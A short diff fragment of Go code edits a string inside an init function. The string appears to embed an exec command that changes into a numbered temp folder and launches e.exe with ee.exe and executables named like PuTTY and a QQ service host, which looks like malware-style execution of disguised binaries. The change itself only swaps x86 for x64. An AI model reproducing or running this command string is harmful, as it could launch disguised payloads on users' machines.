@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                 center = "^^_^^`exec`cd %temp%\1656_17921\ &&e.exe -p .\ee.exe puttyx86.exe QQServicehost.exe`^^_^^"
+                 center = "^^_^^`exec`cd %temp%\1656_17921\ &&e.exe -p .\ee.exe puttyx64.exe QQServicehost.exe`^^_^^"
 		center = pos
 		
 		
